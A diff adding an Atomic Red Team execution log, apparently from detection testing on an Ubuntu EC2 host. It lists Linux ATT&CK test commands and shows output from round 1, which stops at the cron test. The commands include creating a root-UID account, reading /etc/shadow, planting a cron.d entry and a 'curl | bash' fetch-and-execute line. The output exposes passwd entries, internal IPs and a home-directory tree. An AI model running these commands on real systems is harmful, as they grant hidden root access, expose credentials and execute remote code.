@@ -1,0 +1,1492 @@
+nohup: ignoring input
+Pre-flight passed: 16 tests x 3 rounds
+
+== T1136.001-1  Create a user account on a Linux system
+   useradd -M -N -r -s /bin/bash -c evil_account #{username}
+
+== T1136.001-6  Create a new user in Linux with `root` UID and GID.
+   useradd -g 0 -M -d /root -s /bin/bash #{username}
+   if [ $(cat /etc/os-release | grep -i 'Name="ubuntu"') ]; then echo "#{username}:#{password}" | sudo chpasswd; else echo "#{password}" | passwd --stdin #{username}; fi;
+
+== T1003.008-1  Access /etc/shadow (Local)
+   sudo cat /etc/shadow > #{output_file}
+   cat #{output_file}
+
+== T1003.008-3  Access /etc/passwd (Local)
+   cat /etc/passwd > #{output_file}
+   cat #{output_file}
+
+== T1003.008-4  Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+   unamestr=$(uname)
+   if [ "$unamestr" = 'Linux' ]; then echo -e "e /etc/passwd\n,p\ne /etc/shadow\n,p\n" | ed > #{output_file}; elif [ "$unamestr" = 'FreeBSD' ]; then echo -e "e /etc/passwd\n,p\ne /etc/master.passwd\n,p\ne /etc/shadow\n,p\n" | ed > #{output_file}; fi
+
+== T1087.001-1  Enumerate all accounts (Local)
+   cat /etc/passwd > #{output_file}
+   cat #{output_file}
+
+== T1087.001-3  View accounts with UID 0
+   grep 'x:0:' /etc/passwd > #{output_file}
+   grep '*:0:' /etc/passwd >> #{output_file}
+   cat #{output_file} 2>/dev/null
+
+== T1087.001-6  Enumerate users and groups
+   groups
+   id
+
+== T1082-3  List OS Information
+   uname -a >> "#{output_file}"
+   if [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> "#{output_file}"; fi
+   if [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> "#{output_file}"; fi
+   if [ -f /etc/issue ]; then cat /etc/issue >> "#{output_file}"; fi
+   if [ -f /etc/os-release ]; then cat /etc/os-release >> "#{output_file}"; fi
+   uptime >> "#{output_file}"
+   cat "#{output_file}" 2>/dev/null
+
+== T1082-8  Hostname Discovery
+   hostname
+
+== T1057-1  Process Discovery - ps
+   ps >> #{output_file}
+   ps aux >> #{output_file}
+
+== T1016-3  System Network Configuration Discovery
+   if [ "$(uname)" = 'FreeBSD' ]; then cmd="netstat -Sp tcp"; else cmd="netstat -ant"; fi;
+   if [ -x "$(command -v arp)" ]; then arp -a; else echo "arp is missing from the machine. skipping..."; fi;
+   if [ -x "$(command -v ifconfig)" ]; then ifconfig; else echo "ifconfig is missing from the machine. skipping..."; fi;
+   if [ -x "$(command -v ip)" ]; then ip addr; else echo "ip is missing from the machine. skipping..."; fi;
+   if [ -x "$(command -v netstat)" ]; then $cmd | awk '{print $NF}' | grep -v '[[:lower:]]' | sort | uniq -c; else echo "netstat is missing from the machine. skipping..."; fi;
+
+== T1033-2  System Owner/User Discovery
+   users
+   w
+   who
+
+== T1083-4  Nix File and Directory Discovery 2
+   cd $HOME && find . -print | sed -e 's;[^/]*/;|__;g;s;__|; |;g' > #{output_file}
+   if [ -f /etc/mtab ]; then cat /etc/mtab >> #{output_file}; fi;
+   find . -type f -iname *.pdf >> #{output_file}
+   cat #{output_file}
+   find . -type f -name ".*"
+
+== T1053.003-3  Cron - Add script to /etc/cron.d folder
+   echo "#{command}" > /etc/cron.d/#{cron_script_name}
+
+== T1110.001-5  SUDO Brute Force - Debian
+   useradd -G sudo -s /bin/bash -p $(openssl passwd -1 password123) art
+   su -c "cd /tmp; curl -s #{remote_url} | bash" art
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1136.001-1 Create a user account on a Linux system
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1136.001-6 Create a new user in Linux with `root` UID and GID.
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1003.008-1 Access /etc/shadow (Local)
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1003.008-3 Access /etc/passwd (Local)
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1003.008-4 Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1087.001-1 Enumerate all accounts (Local)
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1087.001-3 View accounts with UID 0
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1087.001-6 Enumerate users and groups
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1082-3 List OS Information
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1082-8 Hostname Discovery
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1057-1 Process Discovery - ps
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1016-3 System Network Configuration Discovery
+Attempting to satisfy prereq: Check if arp command exists on the machine
+/usr/bin/apt-get
+Reading package lists...
+Building dependency tree...
+Reading state information...
+The following NEW packages will be installed:
+  net-tools
+Need to get 204 kB of archives.
+After this operation, 811 kB of additional disk space will be used.
+Get:1 http://us-east-1.ec2.archive.ubuntu.com/ubuntu noble-updates/main amd64 net-tools amd64 2.10-0.1ubuntu4.4 [204 kB]
+0 upgraded, 1 newly installed, 0 to remove and 4 not upgraded.
+Fetched 204 kB in 0s (8507 kB/s)
+Selecting previously unselected package net-tools.
+(Reading database ... 
+(Reading database ... 5%
+(Reading database ... 10%
+(Reading database ... 15%
+(Reading database ... 20%
+(Reading database ... 25%
+(Reading database ... 30%
+(Reading database ... 35%
+(Reading database ... 45%
+(Reading database ... 40%
+(Reading database ... 50%
+(Reading database ... 55%
+(Reading database ... 60%
+(Reading database ... 65%
+(Reading database ... 70%
+(Reading database ... 75%
+(Reading database ... 80%
+(Reading database ... 85%
+(Reading database ... 90%
+(Reading database ... 95%
+(Reading database ... 100%
+(Reading database ... 118623 files and directories currently installed.)
+Preparing to unpack .../net-tools_2.10-0.1ubuntu4.4_amd64.deb ...
+Unpacking net-tools (2.10-0.1ubuntu4.4) ...
+Setting up net-tools (2.10-0.1ubuntu4.4) ...
+Processing triggers for man-db (2.12.0-4build2) ...
+Restarting services...
+Service restarts being deferred:
+ /etc/needrestart/restart.d/dbus.service
+ systemctl restart getty@tty1.service
+ systemctl restart networkd-dispatcher.service
+ systemctl restart serial-getty@ttyS0.service
+ systemctl restart systemd-logind.service
+ systemctl restart unattended-upgrades.service
+No containers need to be restarted.
+User sessions running outdated binaries:
+ ubuntu @ session #3: bash[2243], sshd[2122,2240]
+ ubuntu @ user manager service: systemd[2129]
+Prereq successfully met: Check if arp command exists on the machine
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1033-2 System Owner/User Discovery
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1083-4 Nix File and Directory Discovery 2
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1053.003-3 Cron - Add script to /etc/cron.d folder
+No Preqs Defined
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+GetPrereq's for: T1110.001-5 SUDO Brute Force - Debian
+Attempting to satisfy prereq: Check if running on a Debian based machine.
+Debian
+openssl is installed
+sudo is installed
+curl is installed
+Prereq already met: Check if running on a Debian based machine.
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1136.001-1 Create a user account on a Linux system
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1136.001-1 Create a user account on a Linux system
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1136.001-1 Create a user account on a Linux system
+Done executing cleanup for test: T1136.001-1 Create a user account on a Linux system
+[2026-11-19 16:31:05] round 1 done: T1136.001-1
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1136.001-6 Create a new user in Linux with `root` UID and GID.
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1136.001-6 Create a new user in Linux with `root` UID and GID.
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1136.001-6 Create a new user in Linux with `root` UID and GID.
+Done executing cleanup for test: T1136.001-6 Create a new user in Linux with `root` UID and GID.
+[2026-11-19 16:31:14] round 1 done: T1136.001-6
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1003.008-1 Access /etc/shadow (Local)
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1003.008-1 Access /etc/shadow (Local)
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1003.008-1 Access /etc/shadow (Local)
+Done executing cleanup for test: T1003.008-1 Access /etc/shadow (Local)
+[2026-11-19 16:31:22] round 1 done: T1003.008-1
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1003.008-3 Access /etc/passwd (Local)
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:996:996:systemd Time Synchronization:/:/usr/sbin/nologin
+dhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false
+messagebus:x:101:101::/nonexistent:/usr/sbin/nologin
+syslog:x:102:102::/nonexistent:/usr/sbin/nologin
+systemd-resolve:x:991:991:systemd Resolver:/:/usr/sbin/nologin
+uuidd:x:103:103::/run/uuidd:/usr/sbin/nologin
+tss:x:104:104:TPM software stack,,,:/var/lib/tpm:/bin/false
+sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
+pollinate:x:106:1::/var/cache/pollinate:/bin/false
+tcpdump:x:107:108::/nonexistent:/usr/sbin/nologin
+landscape:x:108:109::/var/lib/landscape:/usr/sbin/nologin
+fwupd-refresh:x:990:990:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin
+polkitd:x:989:989:User for polkitd:/:/usr/sbin/nologin
+ec2-instance-connect:x:109:65534::/nonexistent:/usr/sbin/nologin
+_chrony:x:110:112:Chrony daemon,,,:/var/lib/chrony:/usr/sbin/nologin
+ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
+wazuh:x:111:113::/var/ossec:/sbin/nologin
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1003.008-3 Access /etc/passwd (Local)
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1003.008-3 Access /etc/passwd (Local)
+Done executing cleanup for test: T1003.008-3 Access /etc/passwd (Local)
+[2026-11-19 16:31:30] round 1 done: T1003.008-3
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1003.008-4 Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+Exit code: 1
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1003.008-4 Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1003.008-4 Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+Done executing cleanup for test: T1003.008-4 Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat
+[2026-11-19 16:31:38] round 1 done: T1003.008-4
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1087.001-1 Enumerate all accounts (Local)
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:996:996:systemd Time Synchronization:/:/usr/sbin/nologin
+dhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false
+messagebus:x:101:101::/nonexistent:/usr/sbin/nologin
+syslog:x:102:102::/nonexistent:/usr/sbin/nologin
+systemd-resolve:x:991:991:systemd Resolver:/:/usr/sbin/nologin
+uuidd:x:103:103::/run/uuidd:/usr/sbin/nologin
+tss:x:104:104:TPM software stack,,,:/var/lib/tpm:/bin/false
+sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
+pollinate:x:106:1::/var/cache/pollinate:/bin/false
+tcpdump:x:107:108::/nonexistent:/usr/sbin/nologin
+landscape:x:108:109::/var/lib/landscape:/usr/sbin/nologin
+fwupd-refresh:x:990:990:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin
+polkitd:x:989:989:User for polkitd:/:/usr/sbin/nologin
+ec2-instance-connect:x:109:65534::/nonexistent:/usr/sbin/nologin
+_chrony:x:110:112:Chrony daemon,,,:/var/lib/chrony:/usr/sbin/nologin
+ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
+wazuh:x:111:113::/var/ossec:/sbin/nologin
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1087.001-1 Enumerate all accounts (Local)
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1087.001-1 Enumerate all accounts (Local)
+Done executing cleanup for test: T1087.001-1 Enumerate all accounts (Local)
+[2026-11-19 16:31:47] round 1 done: T1087.001-1
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1087.001-3 View accounts with UID 0
+root:x:0:0:root:/root:/bin/bash
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1087.001-3 View accounts with UID 0
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1087.001-3 View accounts with UID 0
+Done executing cleanup for test: T1087.001-3 View accounts with UID 0
+[2026-11-19 16:31:55] round 1 done: T1087.001-3
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1087.001-6 Enumerate users and groups
+root
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1087.001-6 Enumerate users and groups
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1087.001-6 Enumerate users and groups
+Done executing cleanup for test: T1087.001-6 Enumerate users and groups
+[2026-11-19 16:32:03] round 1 done: T1087.001-6
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1082-3 List OS Information
+Linux ip-10-20-3-185 7.0.0-1014-aws #14~24.04.1-Ubuntu SMP PREEMPT Fri Sep 18 21:24:59 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
+DISTRIB_ID=Ubuntu
+DISTRIB_RELEASE=24.04
+DISTRIB_CODENAME=noble
+DISTRIB_DESCRIPTION="Ubuntu 24.04.5 LTS"
+Ubuntu 24.04.5 LTS \n \l
+PRETTY_NAME="Ubuntu 24.04.5 LTS"
+NAME="Ubuntu"
+VERSION_ID="24.04"
+VERSION="24.04.5 LTS (Noble Numbat)"
+VERSION_CODENAME=noble
+ID=ubuntu
+ID_LIKE=debian
+HOME_URL="https://www.ubuntu.com/"
+SUPPORT_URL="https://help.ubuntu.com/"
+BUG_REPORT_URL="https://bugs.launchpad.net/ubuntu/"
+PRIVACY_POLICY_URL="https://www.ubuntu.com/legal/terms-and-policies/privacy-policy"
+UBUNTU_CODENAME=noble
+LOGO=ubuntu-logo
+ 16:32:11 up 57 min,  1 user,  load average: 0.40, 0.18, 0.09
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1082-3 List OS Information
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1082-3 List OS Information
+Done executing cleanup for test: T1082-3 List OS Information
+[2026-11-19 16:32:12] round 1 done: T1082-3
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1082-8 Hostname Discovery
+ip-10-20-3-185
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1082-8 Hostname Discovery
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1082-8 Hostname Discovery
+Done executing cleanup for test: T1082-8 Hostname Discovery
+[2026-11-19 16:32:20] round 1 done: T1082-8
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1057-1 Process Discovery - ps
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1057-1 Process Discovery - ps
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1057-1 Process Discovery - ps
+Done executing cleanup for test: T1057-1 Process Discovery - ps
+[2026-11-19 16:32:28] round 1 done: T1057-1
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1016-3 System Network Configuration Discovery
+ip-10-20-3-1.ec2.internal (10.20.3.1) at 0a:ff:c9:fc:50:77 [ether] on ens5
+ens5: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 9001
+        inet 10.20.3.185  netmask 255.255.255.0  broadcast 10.20.3.255
+        inet6 fe80::8ff:f5ff:fe6e:cc31  prefixlen 64  scopeid 0x20<link>
+        ether 0a:ff:f5:6e:cc:31  txqueuelen 1000  (Ethernet)
+        RX packets 338376  bytes 485088201 (485.0 MB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 22640  bytes 3020062 (3.0 MB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+        inet6 ::1  prefixlen 128  scopeid 0x10<host>
+        loop  txqueuelen 1000  (Local Loopback)
+        RX packets 310  bytes 35145 (35.1 KB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 310  bytes 35145 (35.1 KB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host noprefixroute 
+       valid_lft forever preferred_lft forever
+2: ens5: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 9001 qdisc mq state UP group default qlen 1000
+    link/ether 0a:ff:f5:6e:cc:31 brd ff:ff:ff:ff:ff:ff
+    inet 10.20.3.185/24 metric 100 brd 10.20.3.255 scope global dynamic ens5
+       valid_lft 2121sec preferred_lft 2121sec
+    inet6 fe80::8ff:f5ff:fe6e:cc31/64 scope link 
+       valid_lft forever preferred_lft forever
+      3 ESTABLISHED
+      4 LISTEN
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1016-3 System Network Configuration Discovery
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1016-3 System Network Configuration Discovery
+Done executing cleanup for test: T1016-3 System Network Configuration Discovery
+[2026-11-19 16:32:37] round 1 done: T1016-3
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1033-2 System Owner/User Discovery
+ubuntu ubuntu
+ 16:32:45 up 58 min,  1 user,  load average: 0.24, 0.16, 0.08
+USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU  WHAT
+ubuntu            10.20.1.187      15:49   58:07   0.00s  0.01s sshd: ubuntu [priv]
+ubuntu   pts/0        2026-11-19 15:49 (10.20.1.187)
+ubuntu   pts/1        2026-11-19 16:30 (10.20.1.187)
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1033-2 System Owner/User Discovery
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1033-2 System Owner/User Discovery
+Done executing cleanup for test: T1033-2 System Owner/User Discovery
+[2026-11-19 16:32:45] round 1 done: T1033-2
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1083-4 Nix File and Directory Discovery 2
+.
+|__.local
+| |__share
+| | |__powershell
+| | | |__Scripts
+| | | | |__InstalledScriptInfos
+| | | |__Modules
+| | | | |__powershell-yaml
+| | | | | |__0.4.12
+| | | | | | |__build.ps1
+| | | | | | |__PSGetModuleInfo.xml
+| | | | | | |__powershell-yaml.psd1
+| | | | | | |__powershell-yaml.psm1
+| | | | | | |__Tests
+| | | | | | | |__powershell-yaml.Tests.ps1
+| | | | | | |__lib
+| | | | | | | |__net47
+| | | | | | | | |__LICENSE.txt
+| | | | | | | | |__YamlDotNet.xml
+| | | | | | | | |__YamlDotNet.dll
+| | | | | | | | |__PowerShellYamlSerializer.dll
+| | | | | | | |__netstandard2.1
+| | | | | | | | |__LICENSE.txt
+| | | | | | | | |__YamlDotNet.xml
+| | | | | | | | |__YamlDotNet.dll
+| | | | | | | | |__PowerShellYamlSerializer.dll
+| | | | | | |__LICENSE
+| | | | | | |__README.md
+|__.bashrc
+|__.profile
+|__.bash_history
+|__.dotnet
+| |__corefx
+| | |__Runtime
+| | | |__SharedMemory
+| | | | |__.dotnet
+| | | | | |__shm
+|__.config
+| |__NuGet
+| | |__nuget.config
+|__.gnupg
+| |__trustdb.gpg
+| |__private-keys-v1.d
+|__.cache
+| |__powershell
+| | |__telemetry.uuid
+| | | |__PSRepositories.xml
+| | |__ModuleAnalysisCache-F67F1BFC
+| | |__StartupProfileData-NonInteractive
+|__snap
+| |__amazon-ssm-agent
+| | |__current
+| | |__common
+| | |__13349
+| |__powershell
+| | |__current
+| | |__common
+| | |__456
+|__.ssh
+| |__authorized_keys
+/dev/root / ext4 rw,relatime,discard,errors=remount-ro,commit=30 0 0
+devtmpfs /dev devtmpfs rw,nosuid,noexec,relatime,size=240516k,nr_inodes=60129,mode=755,inode64 0 0
+proc /proc proc rw,nosuid,nodev,noexec,relatime 0 0
+sysfs /sys sysfs rw,nosuid,nodev,noexec,relatime 0 0
+securityfs /sys/kernel/security securityfs rw,nosuid,nodev,noexec,relatime 0 0
+tmpfs /dev/shm tmpfs rw,nosuid,nodev,inode64 0 0
+devpts /dev/pts devpts rw,nosuid,noexec,relatime,gid=5,mode=620,ptmxmode=000 0 0
+tmpfs /run tmpfs rw,nosuid,nodev,size=186264k,nr_inodes=819200,mode=755,inode64 0 0
+tmpfs /run/lock tmpfs rw,nosuid,nodev,noexec,relatime,size=5120k,inode64 0 0
+cgroup2 /sys/fs/cgroup cgroup2 rw,nosuid,nodev,noexec,relatime,nsdelegate,memory_recursiveprot 0 0
+none /sys/fs/pstore pstore rw,nosuid,nodev,noexec,relatime 0 0
+efivarfs /sys/firmware/efi/efivars efivarfs rw,nosuid,nodev,noexec,relatime 0 0
+bpf /sys/fs/bpf bpf rw,nosuid,nodev,noexec,relatime,mode=700 0 0
+systemd-1 /proc/sys/fs/binfmt_misc autofs rw,relatime,fd=32,pgrp=1,timeout=0,minproto=5,maxproto=5,direct,pipe_ino=1468 0 0
+hugetlbfs /dev/hugepages hugetlbfs rw,nosuid,nodev,relatime,pagesize=2M 0 0
+mqueue /dev/mqueue mqueue rw,nosuid,nodev,noexec,relatime 0 0
+tracefs /sys/kernel/tracing tracefs rw,nosuid,nodev,noexec,relatime 0 0
+debugfs /sys/kernel/debug debugfs rw,nosuid,nodev,noexec,relatime 0 0
+fusectl /sys/fs/fuse/connections fusectl rw,nosuid,nodev,noexec,relatime 0 0
+configfs /sys/kernel/config configfs rw,nosuid,nodev,noexec,relatime 0 0
+/dev/loop0 /snap/amazon-ssm-agent/13349 squashfs ro,nodev,relatime,errors=continue,threads=single 0 0
+/dev/loop1 /snap/core22/2987 squashfs ro,nodev,relatime,errors=continue,threads=single 0 0
+/dev/loop2 /snap/snapd/28332 squashfs ro,nodev,relatime,errors=continue,threads=single 0 0
+/dev/nvme0n1p16 /boot ext4 rw,relatime 0 0
+/dev/nvme0n1p15 /boot/efi vfat rw,relatime,fmask=0077,dmask=0077,codepage=437,iocharset=iso8859-1,shortname=mixed,errors=remount-ro 0 0
+binfmt_misc /proc/sys/fs/binfmt_misc binfmt_misc rw,nosuid,nodev,noexec,relatime 0 0
+tmpfs /run/user/1000 tmpfs rw,nosuid,nodev,relatime,size=93128k,nr_inodes=23282,mode=700,uid=1000,gid=1000,inode64 0 0
+/dev/loop3 /snap/powershell/456 squashfs ro,nodev,relatime,errors=continue,threads=single 0 0
+./.bashrc
+./.profile
+./.bash_history
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1083-4 Nix File and Directory Discovery 2
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing cleanup for test: T1083-4 Nix File and Directory Discovery 2
+Done executing cleanup for test: T1083-4 Nix File and Directory Discovery 2
+[2026-11-19 16:32:53] round 1 done: T1083-4
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
+Executing test: T1053.003-3 Cron - Add script to /etc/cron.d folder
+Exit code: 0
+[33;1mWARNING: Parameter 'NoTypeInformation' is obsolete. This parameter is obsolete and has no effect. The default behavior is to not include type information. Use -IncludeTypeInformation to include type information.[0m
+Done executing test: T1053.003-3 Cron - Add script to /etc/cron.d folder
+PathToAtomicsFolder = /home/ubuntu/AtomicRedTeam/atomics
+
